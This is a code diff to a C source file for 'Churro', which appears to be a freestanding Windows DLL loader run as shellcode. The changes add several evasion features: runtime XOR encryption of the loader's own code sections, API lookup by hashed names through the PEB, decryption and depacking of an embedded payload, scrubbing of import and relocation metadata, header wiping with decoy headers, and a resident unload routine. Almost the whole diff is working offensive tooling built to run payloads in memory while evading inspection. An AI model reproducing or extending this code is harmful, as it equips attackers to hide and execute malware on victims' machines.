@@ -3,9 +3,9 @@
 /*
  * Churro's freestanding, in-process Windows DLL loader.
  *
- * The build target is ELF so all three architectures can use genuinely
- * PC-relative code. Calls into Windows retain the Windows ABI explicitly.
- * No C runtime or imported functions are linked into this image.
+ * ELF and COFF targets provide position-independent code; COFF also supplies
+ * native 64-bit unwind records. Calls into Windows retain the Windows ABI
+ * explicitly. No C runtime or imported functions are linked into this image.
  */
 #include <stddef.h>
 #include <stdint.h>
@@ -44,7 +44,8 @@ enum {
 };
 enum { PAGE_NOACCESS = 1, PAGE_READONLY = 2, PAGE_READWRITE = 4,
        PAGE_EXECUTE = 16, PAGE_EXECUTE_READ = 32,
-       PAGE_EXECUTE_READWRITE = 64, PAGE_EXECUTE_WRITECOPY = 128, MEM_COMMIT_RESERVE = 0x3000,
+       PAGE_EXECUTE_READWRITE = 64, PAGE_EXECUTE_WRITECOPY = 128, MEM_COMMIT = 0x1000,
+       MEM_COMMIT_RESERVE = 0x3000,
        MEM_RELEASE = 0x8000, MAX_IMAGE = 0x20000000, MAX_MODULES = 4096,
        SECTION_ALL_ACCESS = 0x000f001f, SEC_IMAGE = 0x1000000, SEC_COMMIT = 0x8000000,
        GENERIC_READ = 0x80000000, OPEN_EXISTING = 3, DECODER_SIZE = 4096 };
@@ -62,12 +63,42 @@ _Static_assert(sizeof(struct config) == 480, "config layout");
 #ifdef CHURRO_TEST
 #define CONFIG_ATTRIBUTES
 #define START_ATTRIBUTES
+#define RESIDENT_ATTRIBUTES
+#define GROUP_ATTRIBUTES(group)
 #else
 #define CONFIG_ATTRIBUTES __attribute__((section(".churro_config"), used, aligned(1)))
+#if defined(_WIN32)
+#define START_ATTRIBUTES __attribute__((section(".text"), used, visibility("hidden")))
+#else
 #define START_ATTRIBUTES __attribute__((section(".text.churro_start"), used, visibility("hidden")))
 #endif
+#define RESIDENT_ATTRIBUTES __attribute__((section(".text.churro_resident"), used, visibility("hidden"), noinline))
+#define GROUP_ATTRIBUTES(group) __attribute__((section(".text.churro_" group), used, visibility("hidden"), noinline))
+#endif
+#define HASH_ATTRIBUTES GROUP_ATTRIBUTES("hash")
+#define CIPHER_ATTRIBUTES GROUP_ATTRIBUTES("cipher")
+#define DEPACK_ATTRIBUTES GROUP_ATTRIBUTES("depack")
+#define MAIN_ATTRIBUTES GROUP_ATTRIBUTES("main")
+#ifdef CHURRO_TEST
+#define STATE_ATTRIBUTES
+#else
+#define STATE_ATTRIBUTES __attribute__((section(".data.churro_resident"), used, visibility("hidden")))
+#endif
+
+/* The linker symbols delimit complete, page-aligned encryption ranges. */
+extern u8 churro_hash_start[], churro_hash_end[] __attribute__((visibility("hidden")));
+extern u8 churro_cipher_start[], churro_cipher_end[] __attribute__((visibility("hidden")));
+extern u8 churro_depack_start[], churro_depack_end[] __attribute__((visibility("hidden")));
+extern u8 churro_main_start[], churro_main_end[] __attribute__((visibility("hidden")));
+#ifdef CHURRO_TEST
+u8 churro_hash_start[1], churro_hash_end[1];
+u8 churro_cipher_start[1], churro_cipher_end[1];
+u8 churro_depack_start[1], churro_depack_end[1];
+u8 churro_main_start[1], churro_main_end[1];
+#endif
+
 /* volatile prevents the compiler from substituting unpatched initial values. */
-static const volatile struct config config CONFIG_ATTRIBUTES = {
+static volatile struct config config CONFIG_ATTRIBUTES = {
       {'C','H','U','R','R','O','0','1'}, 2, 0, 0, 0, 0, 0,
       0, {0}, {0}, 0, {0}, {0}, {0}
     };
@@ -128,6 +159,144 @@ void *memset(void *d, int c, size_t n) {
   return d;
 }
 
+/* Active counts live outside every encrypted range. A zero key disables its
+ * group independently, including when descriptor bit 5 is set. */
+static volatile u32 section_active[4] STATE_ATTRIBUTES = {0, 0, 0, 0};
+START_ATTRIBUTES u32 ENTRY_ABI churro_start(void);
+
+#if !defined(CHURRO_TEST) && defined(__aarch64__)
+/* LLVM may lower an escaped extern-array address through GOT. LLD relaxes
+ * that to a literal LDR on ARM64, whose 64-bit absolute value is not PIC after
+ * the raw blob is copied. Explicit ADR keeps every boundary PC-relative. */
+#define SECTION_ADDRESS(variable, symbol) __asm__("adr %0, " #symbol : "=r"(variable))
+#elif !defined(CHURRO_TEST) && defined(__i386__)
+/* The corresponding 386 relaxation leaves an absolute pointer in a GOT slot.
+ * GOTOFF instead materializes base + link-time RVA directly. */
+#define SECTION_ADDRESS(variable, symbol) __asm__("leal " #symbol "@GOTOFF(%%ebx), %0" : "=r"(variable))
+#elif !defined(CHURRO_TEST) && defined(__x86_64__)
+#define SECTION_ADDRESS(variable, symbol) __asm__("leaq " #symbol "(%%rip), %0" : "=r"(variable))
+#else
+#define SECTION_ADDRESS(variable, symbol) (variable = symbol)
+#endif
+
+#ifdef CHURRO_TEST
+#define TEST_BOUNDARY(name) u8 name[1]
+TEST_BOUNDARY(churro_hash_start);
+TEST_BOUNDARY(churro_hash_end);
+TEST_BOUNDARY(churro_cipher_start);
+TEST_BOUNDARY(churro_cipher_end);
+TEST_BOUNDARY(churro_depack_start);
+TEST_BOUNDARY(churro_depack_end);
+TEST_BOUNDARY(churro_main_start);
+TEST_BOUNDARY(churro_main_end);
+TEST_BOUNDARY(churro_pdata_start);
+TEST_BOUNDARY(churro_pdata_end);
+#endif
+
+static void section_bounds(u32 index, u8 **start, u8 **end) {
+  switch (index) {
+    case 0:
+      SECTION_ADDRESS(*start, churro_hash_start); SECTION_ADDRESS(*end, churro_hash_end); break;
+    case 1:
+      SECTION_ADDRESS(*start, churro_cipher_start); SECTION_ADDRESS(*end, churro_cipher_end); break;
+    case 2:
+      SECTION_ADDRESS(*start, churro_depack_start); SECTION_ADDRESS(*end, churro_depack_end); break;
+    default:
+      SECTION_ADDRESS(*start, churro_main_start); SECTION_ADDRESS(*end, churro_main_end); break;
+  }
+}
+
+static void cache_sync(u8 *start, u8 *end) {
+#if defined(__aarch64__)
+  uptr first = (uptr)start & ~(uptr)63, last = (uptr)end;
+  for (uptr p = first; p < last; p += 64) __asm__ volatile("dc cvau, %0" :: "r"(p) : "memory");
+  __asm__ volatile("dsb ish" ::: "memory");
+  for (uptr p = first; p < last; p += 64) __asm__ volatile("ic ivau, %0" :: "r"(p) : "memory");
+  __asm__ volatile("dsb ish; isb" ::: "memory");
+#else
+  (void)start; (void)end;
+  __asm__ volatile("" ::: "memory");
+#endif
+}
+
+static int section_protect(struct api *a, u8 *start, u8 *end, u32 protection) {
+  if (!a || !a->protect) return 1;
+  u32 old;
+  u8 *loader = (u8 *)churro_start;
+  size_t length = (size_t)config.decode_len;
+  if (config.flags & 2) { loader -= DECODER_SIZE; length += DECODER_SIZE; }
+  (void)start; (void)end;
+  return a->protect(loader, length, protection, &old) != 0;
+}
+
+static int section_flush(struct api *a, u8 *start, u8 *end) {
+  cache_sync(start, end);
+  return !a || !a->flush ||
+         a->flush((void *)(uptr)-1, start, (size_t)(end - start)) != 0;
+}
+
+static void section_xor(u8 *start, u8 *end, u8 key) {
+  for (u8 *p = start; p < end; ++p) *p ^= key;
+}
+
+RESIDENT_ATTRIBUTES
+static int section_enter(struct api *a, u32 index) {
+  u8 key = config.reserved3[index];
+  if (!(config.flags & 32) || !key) return 1;
+  u8 *start, *end;
+  section_bounds(index, &start, &end);
+  if (section_active[index]) {
+    if (section_active[index] == 0xffffffffu) return 0;
+    if (!section_protect(a, start, end, PAGE_EXECUTE_READWRITE)) return 0;
+    ++section_active[index];
+    if (!section_protect(a, start, end, PAGE_EXECUTE_READ)) return 0;
+    return 1;
+  }
+  if (!section_protect(a, start, end, PAGE_EXECUTE_READWRITE)) return 0;
+  section_xor(start, end, key);
+  /* Mark active before cache/protection operations so error cleanup knows the
+   * bytes are plaintext even if one of those operations reports failure. */
+  section_active[index] = 1;
+  if (!section_flush(a, start, end)) return 0;
+  return section_protect(a, start, end, PAGE_EXECUTE_READ);
+}
+
+RESIDENT_ATTRIBUTES
+static int section_leave(struct api *a, u32 index) {
+  u8 key = config.reserved3[index];
+  if (!(config.flags & 32) || !key || !section_active[index]) return 1;
+  u8 *start, *end;
+  section_bounds(index, &start, &end);
+  if (section_active[index] > 1) {
+    if (!section_protect(a, start, end, PAGE_EXECUTE_READWRITE)) return 0;
+    --section_active[index];
+    if (!section_protect(a, start, end, PAGE_EXECUTE_READ)) return 0;
+    return 1;
+  }
+  if (!section_protect(a, start, end, PAGE_EXECUTE_READWRITE)) return 0;
+  section_xor(start, end, key);
+  int ok = section_flush(a, start, end);
+  section_active[index] = 0;
+  if (!section_protect(a, start, end, PAGE_EXECUTE_READ)) ok = 0;
+  return ok;
+}
+
+static int sections_reset(struct api *a) {
+  int ok = 1;
+  for (u32 i = 0; i < 4; ++i) {
+    while (section_active[i]) {
+      u32 before = section_active[i];
+      if (!section_leave(a, i)) ok = 0;
+      if (section_active[i] == before) {
+        /* A failed RWX transition leaves plaintext but must not spin forever
+         * while unwinding another loader error. */
+        section_active[i] = 0;
+      }
+    }
+  }
+  return ok;
+}
+
 static u16 read16(const volatile void *p) {
   const volatile u8 *v = p; return (u16)v[0] | ((u16)v[1] << 8);
 }
@@ -168,6 +337,7 @@ static int string_len(const volatile u8 *b, u32 size, u32 off, u32 limit, u32 *l
 }
 static u32 rotate_left(u32 v, u32 n) { return (v << n) | (v >> (32 - n)); }
 static u32 rotate_right(u32 v, u32 n) { return (v >> n) | (v << (32 - n)); }
+HASH_ATTRIBUTES
 static u64 hash_cipher(const u8 *key, u64 input) {
   u32 k[4] = {read32(key), read32(key + 4), read32(key + 8), read32(key + 12)};
   u32 w0 = (u32)input, w1 = (u32)(input >> 32);
@@ -181,6 +351,7 @@ static u64 hash_cipher(const u8 *key, u64 input) {
   }
   return ((u64)w1 << 32) | w0;
 }
+HASH_ATTRIBUTES
 static u64 name_hash(const u8 *name, int insensitive, u64 iv) {
   u8 block[16];
   u64 h = iv;
@@ -228,6 +399,7 @@ static int os_export_directory(u8 *base, u32 *size, u32 *rva, u32 *len) {
   *len = read32(opt + (IS_64 ? 116 : 100));
   return *rva && *len >= 40 && in_range(*rva, *len, *size);
 }
+HASH_ATTRIBUTES
 static void *find_os_module(u64 wanted, u64 iv) {
   u8 *peb = get_peb();
   if (!peb) return 0;
@@ -247,6 +419,7 @@ static void *find_os_module(u64 wanted, u64 iv) {
   }
   return 0;
 }
+HASH_ATTRIBUTES
 static void *os_export(struct api *a, u8 *base, u64 wanted, u64 iv) {
   u32 size, rva, len;
   if (!os_export_directory(base, &size, &rva, &len)) return 0;
@@ -422,6 +595,7 @@ static int depack(const u8 *src, u32 size, u8 *dst, u32 length) {
   }
   return 0;
 }
+DEPACK_ATTRIBUTES
 static u32 crc32(const u8 *b, u32 len) {
   u32 crc = 0xffffffffu;
   for (u32 i = 0; i < len; ++i) {
@@ -430,6 +604,7 @@ static u32 crc32(const u8 *b, u32 len) {
   }
   return ~crc;
 }
+CIPHER_ATTRIBUTES
 static void payload_block(const volatile u8 *key, u8 *block) {
   u32 w[4] = {read32(block), read32(block + 4), read32(block + 8), read32(block + 12)};
   u32 k[4] = {read32(key), read32(key + 4), read32(key + 8), read32(key + 12)};
@@ -443,6 +618,7 @@ static void payload_block(const volatile u8 *key, u8 *block) {
   }
   for (u32 i = 0; i < 4; ++i) write32(block + i * 4, w[i] ^ k[i]);
 }
+CIPHER_ATTRIBUTES
 static void payload_crypt(const volatile u8 *key, const volatile u8 *initial, u8 *data, u32 length) {
   u8 counter[16], stream[16];
   for (u32 i = 0; i < 16; ++i) counter[i] = initial[i];
@@ -455,6 +631,7 @@ static void payload_crypt(const volatile u8 *key, const volatile u8 *initial, u8
     for (u32 i = 16; i-- > 0;) if (++counter[i]) break;
   }
 }
+DEPACK_ATTRIBUTES
 static int depack_ap32(const u8 *src, u32 size, u8 *dst, u32 length) {
   if (size < 24 || read32(src) != 0x32335041 || read32(src + 16) != length) return 0;
   u32 header = read32(src + 4), packed = read32(src + 8);
@@ -470,6 +647,18 @@ struct pe {
   u8 directory_storage[128];
   u64 preferred_base;
 };
+struct load_context {
+  struct api a;
+  struct pe p;
+  u8 *image, *function_table, *loader_table, *native_module, *section_headers;
+  void **modules;
+  u32 count, active;
+};
+STATE_ATTRIBUTES static struct load_context context;
+#if IS_64
+extern u8 churro_pdata_start[], churro_pdata_end[] __attribute__((visibility("hidden")));
+#endif
+MAIN_ATTRIBUTES
 static int parse_pe(const u8 *raw, u32 len, struct pe *p) {
   if (len < 64 || read16(raw) != 0x5a4d) return 0;
   u32 nt = read32(raw + 0x3c);
@@ -516,6 +705,7 @@ static int parse_pe(const u8 *raw, u32 len, struct pe *p) {
   }
   return 1;
 }
+MAIN_ATTRIBUTES
 static int executable(const struct pe *p, u32 rva) {
   for (u32 i = 0; i < p->section_count; ++i) {
     const u8 *s = p->sections + i * 40;
@@ -525,7 +715,8 @@ static int executable(const struct pe *p, u32 rva) {
   }
   return 0;
 }
-static int relocations(u8 *image, const struct pe *p) {
+MAIN_ATTRIBUTES
+static int relocate(u8 *image, const struct pe *p) {
   uptr delta = (uptr)image - (uptr)p->preferred_base;
   if (!delta) return 1;
   u32 rva = read32(p->data_dirs + 5 * 8), len = read32(p->data_dirs + 5 * 8 + 4);
@@ -573,6 +764,7 @@ static int import_thunks(struct api *a, u8 *image, u32 size, void *module, u32 l
   }
   return 0;
 }
+MAIN_ATTRIBUTES
 static int imports(struct api *a, u8 *image, const struct pe *p, void **modules, u32 *count, int delay) {
   u32 index = delay ? 13 : 1, step = delay ? 32 : 20;
   u32 rva = read32(p->data_dirs + index * 8), size = read32(p->data_dirs + index * 8 + 4);
@@ -601,10 +793,65 @@ static int imports(struct api *a, u8 *image, const struct pe *p, void **modules,
   }
   return 0;
 }
+
+MAIN_ATTRIBUTES
+static int metadata_protect(struct api *a, u8 *base, size_t size, u32 protection, u32 *old) {
+  return a->protect(base, size, protection, old) != 0;
+}
+
+/* Once imports have resolved, a separate lookup thunk array is dead weight;
+ * the IAT remains live and must never be scrubbed. Native delay imports retain
+ * their lookup array until Windows resolves them on first use. */
+MAIN_ATTRIBUTES
+static int scrub_lookup_thunks(struct api *a, u8 *image, u32 size, u32 lookup, u32 iat) {
+  if (!lookup || lookup == iat) return 1;
+  u32 start = lookup;
+  for (u32 i = 0; i < size / sizeof(uptr); ++i) {
+    if (!in_range(lookup, sizeof(uptr), size)) return 0;
+    uptr value = readptr(image + lookup);
+    lookup += sizeof(uptr);
+    if (!value) break;
+  }
+  u32 old;
+  if (!metadata_protect(a, image + start, lookup - start, PAGE_READWRITE, &old)) return 0;
+  for (u32 at = start; at < lookup; at += sizeof(uptr)) writeptr(image + at, 0);
+  return metadata_protect(a, image + start, lookup - start, old, &old);
+}
+
+MAIN_ATTRIBUTES
+static int scrub_import_lookups(struct api *a, u8 *image, const struct pe *p, int delay) {
+  u32 index = delay ? 13 : 1, step = delay ? 32 : 20;
+  u32 rva = read32(p->data_dirs + index * 8), size = read32(p->data_dirs + index * 8 + 4);
+  if (!rva) return 1;
+  for (u32 pos = 0; pos <= size && size - pos >= step; pos += step) {
+    u8 *d = image + rva + pos;
+    u32 name = read32(d + (delay ? 4 : 12));
+    u32 iat = read32(d + (delay ? 12 : 16)), lookup = read32(d + (delay ? 16 : 0));
+    if (!name && !iat && !lookup) return 1;
+    if (!scrub_lookup_thunks(a, image, p->image_size, lookup, iat)) return 0;
+  }
+  return 1;
+}
+
+MAIN_ATTRIBUTES
+static u32 scrub_metadata(struct api *a, u8 *image, const struct pe *p, int native) {
+  u32 rva = read32(p->data_dirs + 5 * 8), len = read32(p->data_dirs + 5 * 8 + 4);
+  if (rva && len) {
+    u32 old;
+    if (!metadata_protect(a, image + rva, len, PAGE_READWRITE, &old)) return PROTECTION;
+    memset(image + rva, 0, len);
+    if (!metadata_protect(a, image + rva, len, native ? PAGE_READONLY : old, &old)) return PROTECTION;
+  }
+  if (!scrub_import_lookups(a, image, p, 0) || (!native && !scrub_import_lookups(a, image, p, 1))) return IMPORTS;
+  return OK;
+}
+
+MAIN_ATTRIBUTES
 static i32 protect_view(struct api *a, u8 *base, size_t size, u32 protection) {
   u32 old;
   return a->protect_native((void *)(uptr)-1, (void **)&base, &size, protection, &old);
 }
+MAIN_ATTRIBUTES
 static u32 protect_image(struct api *a, u8 *image, const struct pe *p) {
   if (protect_view(a, image, p->image_size, PAGE_NOACCESS) < 0) return PROTECTION;
   if (protect_view(a, image, p->headers, PAGE_READONLY) < 0) return PROTECTION;
@@ -624,6 +871,7 @@ static u32 protect_image(struct api *a, u8 *image, const struct pe *p) {
   }
   return a->flush((void *)(uptr)-1, image, p->image_size) ? 0 : PROTECTION;
 }
+MAIN_ATTRIBUTES
 static int section_image(struct api *a, const struct pe *p, void **section, u8 **image, u8 **decoy_headers) {
   void *file = 0;
   i64 size = p->image_size, *sizep = &size;
@@ -656,7 +904,8 @@ static int section_image(struct api *a, const struct pe *p, void **section, u8 *
   }
   return 1;
 }
-static int tls_callbacks(u8 *image, const struct pe *p) {
+MAIN_ATTRIBUTES
+static int tls_callbacks(u8 *image, const struct pe *p, u32 reason) {
   u32 rva = read32(p->data_dirs + 9 * 8), len = read32(p->data_dirs + 9 * 8 + 4);
   if (!rva) return 1;
   if (len < (IS_64 ? 40u : 24u)) return 0;
@@ -670,9 +919,44 @@ static int tls_callbacks(u8 *image, const struct pe *p) {
     if (!address) return 1;
     if (address < (uptr)image || address - (uptr)image >= p->image_size ||
         !executable(p, (u32)(address - (uptr)image))) return 0;
-    ((tls_fn)address)(image, 1, 0);
+    ((tls_fn)address)(image, reason, 0);
   }
   return 0;
+}
+
+/* Keep a stable resident unload entry in the layout. Context-aware cleanup can
+ * use this ABI without changing the descriptor or shellcode runner. */
+RESIDENT_ATTRIBUTES
+u32 ENTRY_ABI churro_unload(void) {
+  if (!(config.flags & 64) || !context.active) return BAD_CONFIG;
+  if (!section_enter(&context.a, 3)) return PROTECTION;
+  if (!section_protect(&context.a, 0, 0, PAGE_EXECUTE_READWRITE)) return PROTECTION;
+  u32 status = OK;
+  if (context.native_module) {
+    if (!(config.flags & 256) && context.a.unload(context.native_module) < 0) status = IMPORTS;
+  } else {
+    if (!tls_callbacks(context.image, &context.p, 3)) status = TLS;
+    if (context.p.entry && !((dllmain_fn)(context.image + context.p.entry))(context.image, 3, 0)) status = DLL_INIT;
+    if (context.function_table && !context.a.delete_table(context.function_table)) status = UNWIND;
+    while (context.count) context.a.unload(context.modules[--context.count]);
+    if (!(config.flags & 256) && context.a.unmap_view((void *)(uptr)-1, context.image) < 0) status = PROTECTION;
+  }
+  if (context.loader_table && !context.a.delete_table(context.loader_table)) status = UNWIND;
+  struct api a = context.a;
+  void **modules = context.modules;
+  u8 *section_headers = context.section_headers;
+  u32 section_count = context.p.section_count;
+  int writable = section_protect(&a, 0, 0, PAGE_EXECUTE_READWRITE);
+  memset(&context, 0, sizeof(context));
+  if (modules) { memset(modules, 0, MAX_MODULES * sizeof(void *)); a.free(modules, 0, MEM_RELEASE); }
+  if (section_headers) { memset(section_headers, 0, section_count * 40); a.free(section_headers, 0, MEM_RELEASE); }
+  if (!writable) {
+    section_protect(&a, 0, 0, PAGE_EXECUTE_READ);
+    return PROTECTION;
+  }
+  if (!section_leave(&a, 3) && !status) status = PROTECTION;
+  if (!section_protect(&a, 0, 0, PAGE_EXECUTE_READ) && !status) status = PROTECTION;
+  return status;
 }
 
 START_ATTRIBUTES
@@ -680,54 +964,111 @@ u32 ENTRY_ABI churro_start(void) {
   if (config.magic[0] != 'C' || config.magic[1] != 'H' || config.magic[2] != 'U' ||
       config.magic[3] != 'R' || config.magic[4] != 'R' || config.magic[5] != 'O' ||
       config.magic[6] != '0' || config.magic[7] != '1' || config.version != 2 ||
-      config.flags > 31 || config.reserved || read32(config.reserved3) || !config.packed_len || !config.raw_len ||
+      config.flags > 511 || !config.packed_len || !config.raw_len ||
       config.packed_len > MAX_IMAGE || config.raw_len > MAX_IMAGE ||
       (!(config.flags & 1) && config.packed_len != config.raw_len) ||
-      ((config.flags & 2) && (config.decode_len < 480 || config.decode_len > MAX_IMAGE)) ||
-      (!(config.flags & 2) && config.decode_len) || ((config.flags & 8) && (config.flags & 16)) ||
+      config.decode_len < 480 || config.decode_len > MAX_IMAGE ||
+      (!(config.flags & 64) && config.reserved) || ((config.flags & 64) && !config.reserved) ||
+      ((config.flags & 8) && (config.flags & 16)) ||
+      ((config.flags & 256) && !(config.flags & 64)) ||
       ((config.flags & 24) && !config.path[0])) return BAD_CONFIG;
+
   struct api a;
-  if (!bootstrap(&a)) {
-    if (a.kernel_ref && a.unload) a.unload(a.kernel_ref);
-    return BOOTSTRAP;
-  }
-  const u8 *raw = churro_payload;
-  if (config.flags & 2) payload_crypt(config.key, config.counter, (u8 *)raw, config.packed_len);
-  u8 *unpacked = 0, *image = 0, *decoy_headers = 0;
-  void **modules = 0;
-  void *function_table = 0, *section = 0, *native_module = 0;
-  u32 count = 0, status = OK, raw_len = config.raw_len;
   struct pe p;
-  if (config.flags & 2) {
-    u32 old;
-    if (!a.protect((void *)raw, config.packed_len, PAGE_READONLY, &old)) { status = PROTECTION; goto done; }
-    if (!a.protect((u8 *)churro_start - DECODER_SIZE, DECODER_SIZE + (size_t)config.decode_len, PAGE_EXECUTE_READ, &old)) {
-      status = PROTECTION; goto done;
+  memset(&a, 0, sizeof(a));
+  memset(&p, 0, sizeof(p));
+  const u8 *raw = churro_payload;
+  u8 *unpacked = 0, *image = 0, *decoy_headers = 0, *section_headers = 0;
+  void **modules = 0;
+  void *function_table = 0, *loader_table = 0, *section = 0, *native_module = 0;
+  u32 count = 0, status = OK, raw_len = config.raw_len;
+
+  /* HASH is needed to discover the protection APIs themselves. The initial
+   * mapping must therefore be writable when its group is encrypted. */
+  if (!section_enter(&a, 0)) { status = PROTECTION; goto done; }
+  if (!bootstrap(&a)) { status = BOOTSTRAP; goto done; }
+  if (!section_leave(&a, 0)) { status = PROTECTION; goto done; }
+#if IS_64
+  {
+    u8 *pdata_start, *pdata_end;
+    SECTION_ADDRESS(pdata_start, churro_pdata_start);
+    SECTION_ADDRESS(pdata_end, churro_pdata_end);
+    size_t bytes = (size_t)(pdata_end - pdata_start);
+#if defined(__aarch64__)
+    const u32 record_size = 8;
+#else
+    const u32 record_size = 12;
+#endif
+    if (bytes && (bytes % record_size || !a.add_table(pdata_start, (u32)(bytes / record_size), (u64)(uptr)churro_start))) {
+      status = UNWIND; goto done;
     }
-    if (!a.flush((void *)(uptr)-1, (const void *)churro_start, (size_t)config.decode_len)) {
+    if (bytes) loader_table = pdata_start;
+  }
+#endif
+
+  if (config.flags & 2) {
+    if (!section_enter(&a, 1)) { status = PROTECTION; goto done; }
+    u32 old;
+    if (!a.protect((void *)raw, config.packed_len, PAGE_READWRITE, &old)) { status = PROTECTION; goto done; }
+    payload_crypt(config.key, config.counter, (u8 *)raw, config.packed_len);
+    if (!section_leave(&a, 1)) { status = PROTECTION; goto done; }
+  }
+
+  /* All profiles finish bootstrap with a read-only payload and an RX loader.
+   * Randomized output also protects its native decoder prefix. Section gates
+   * temporarily restore RWX across the loader so resident state stays writable. */
+  {
+    u32 old;
+    u8 *loader = (u8 *)churro_start;
+    size_t loader_len = (size_t)config.decode_len;
+    if (config.flags & 2) { loader -= DECODER_SIZE; loader_len += DECODER_SIZE; }
+    if (!a.protect((void *)raw, config.packed_len, PAGE_READONLY, &old) ||
+        !a.protect(loader, loader_len, PAGE_EXECUTE_READ, &old) ||
+        !a.flush((void *)(uptr)-1, loader, loader_len)) {
       status = PROTECTION; goto done;
     }
   }
+
   if (config.flags & 1) {
     unpacked = a.alloc(0, raw_len, MEM_COMMIT_RESERVE, PAGE_READWRITE);
     if (!unpacked) { status = ALLOCATION; goto done; }
-    if (!depack_ap32(raw, config.packed_len, unpacked, raw_len)) { status = COMPRESSION; goto done; }
+    if (!section_enter(&a, 2)) { status = PROTECTION; goto done; }
+    int depacked = depack_ap32(raw, config.packed_len, unpacked, raw_len);
+    if (!section_leave(&a, 2) && depacked) { status = PROTECTION; goto done; }
+    if (!depacked) { status = COMPRESSION; goto done; }
     raw = unpacked;
   }
+
+  if (!section_enter(&a, 3)) { status = PROTECTION; goto done; }
   if (!parse_pe(raw, raw_len, &p)) { status = BAD_PE; goto done; }
   if (!config.export_rva || !executable(&p, config.export_rva) ||
       (p.entry && !executable(&p, p.entry))) { status = EXPORT; goto done; }
+  if (config.flags & 64) {
+    section_headers = a.alloc(0, p.section_count * 40, MEM_COMMIT_RESERVE, PAGE_READWRITE);
+    if (!section_headers) { status = ALLOCATION; goto done; }
+    memcpy(section_headers, p.sections, p.section_count * 40);
+    p.sections = section_headers;
+  }
   if (config.flags & 16) {
     u32 path_len;
     if (!string_len(config.path, sizeof(config.path), 0, sizeof(config.path), &path_len)) { status = BAD_CONFIG; goto done; }
     native_module = load_module(&a, config.path, path_len);
     if (!native_module) { status = IMPORTS; goto done; }
+    if (config.flags & 128 && (status = scrub_metadata(&a, native_module, &p, 1))) goto done;
     if (config.flags & 4) {
       if (protect_view(&a, native_module, p.headers, PAGE_READWRITE) < 0) { status = PROTECTION; goto done; }
       memset(native_module, 0, p.headers);
       if (protect_view(&a, native_module, p.headers, PAGE_READONLY) < 0) { status = PROTECTION; goto done; }
     }
     if (unpacked) { memset(unpacked, 0, raw_len); a.free(unpacked, 0, MEM_RELEASE); unpacked = 0; }
+    if (config.flags & 64) {
+      if (!section_protect(&a, 0, 0, PAGE_EXECUTE_READWRITE)) { status = PROTECTION; goto done; }
+      context.a = a; context.p = p; context.native_module = native_module;
+      context.p.data_dirs = context.p.directory_storage;
+      context.loader_table = loader_table; context.section_headers = section_headers; context.active = 1;
+      if (!section_protect(&a, 0, 0, PAGE_EXECUTE_READ)) { status = PROTECTION; goto done; }
+    }
+    if (!section_leave(&a, 3)) { status = PROTECTION; goto done; }
     ((export_fn)(native_module + config.export_rva))();
     goto done;
   }
@@ -740,10 +1081,11 @@ u32 ENTRY_ABI churro_start(void) {
     u32 size = read32(s + 16);
     if (size) memcpy(image + read32(s + 12), raw + read32(s + 20), size);
   }
-  if (!relocations(image, &p)) { status = RELOCATION; goto done; }
+  if (!relocate(image, &p)) { status = RELOCATION; goto done; }
   if (!imports(&a, image, &p, modules, &count, 0) || !imports(&a, image, &p, modules, &count, 1)) {
     status = IMPORTS; goto done;
   }
+  if (config.flags & 128 && (status = scrub_metadata(&a, image, &p, 0))) goto done;
   a.close(section); section = 0;
   if (config.flags & 4) {
     if (config.flags & 8) memcpy(image, decoy_headers, p.headers);
@@ -767,9 +1109,9 @@ u32 ENTRY_ABI churro_start(void) {
     }
   }
 #endif
-  if (!tls_callbacks(image, &p)) { status = TLS; goto done; }
+  if (!tls_callbacks(image, &p, 1)) { status = TLS; goto done; }
   if (p.entry && !((dllmain_fn)(image + p.entry))(image, 1, 0)) { status = DLL_INIT; goto done; }
-  if (modules) {
+  if (modules && !(config.flags & 64)) {
     memset(modules, 0, MAX_MODULES * sizeof(void *));
     a.free(modules, 0, MEM_RELEASE); modules = 0;
   }
@@ -778,19 +1120,37 @@ u32 ENTRY_ABI churro_start(void) {
     a.free(unpacked, 0, MEM_RELEASE); unpacked = 0;
   }
   if (decoy_headers) { memset(decoy_headers, 0, p.headers); a.free(decoy_headers, 0, MEM_RELEASE); decoy_headers = 0; }
+  if (config.flags & 64) {
+    if (!section_protect(&a, 0, 0, PAGE_EXECUTE_READWRITE)) { status = PROTECTION; goto done; }
+    context.a = a; context.p = p; context.image = image; context.modules = modules;
+    context.p.data_dirs = context.p.directory_storage;
+    context.function_table = function_table; context.loader_table = loader_table; context.count = count;
+    context.section_headers = section_headers; context.active = 1;
+    if (!section_protect(&a, 0, 0, PAGE_EXECUTE_READ)) { status = PROTECTION; goto done; }
+  }
+  if (!section_leave(&a, 3)) { status = PROTECTION; goto done; }
   ((export_fn)(image + config.export_rva))();
   /* Successful DLLs, dependencies and unwind registration stay resident:
    * Go/Rust runtimes can retain threads and callbacks after this return. */
 done:
+  if (!sections_reset(&a) && !status) status = PROTECTION;
+  if (!(config.flags & 64) && loader_table) {
+    if (!a.delete_table(loader_table) && !status) status = UNWIND;
+    loader_table = 0;
+  }
   if (status) {
     if (function_table) a.delete_table(function_table);
+    if (loader_table) a.delete_table(loader_table);
     while (count) a.unload(modules[--count]);
     if (native_module) a.unload(native_module);
     if (image) a.unmap_view((void *)(uptr)-1, image);
+    section_protect(&a, 0, 0, PAGE_EXECUTE_READWRITE);
+    context.active = 0;
   }
   if (section) a.close(section);
+  if (section_headers && !context.active) { memset(section_headers, 0, p.section_count * 40); a.free(section_headers, 0, MEM_RELEASE); }
   if (decoy_headers) { memset(decoy_headers, 0, p.headers); a.free(decoy_headers, 0, MEM_RELEASE); }
-  if (modules) { memset(modules, 0, MAX_MODULES * sizeof(void *)); a.free(modules, 0, MEM_RELEASE); }
+  if (modules && !context.active) { memset(modules, 0, MAX_MODULES * sizeof(void *)); a.free(modules, 0, MEM_RELEASE); }
   if (unpacked) { memset(unpacked, 0, raw_len); a.free(unpacked, 0, MEM_RELEASE); }
   if (a.kernel_ref) a.unload(a.kernel_ref);
   return status;
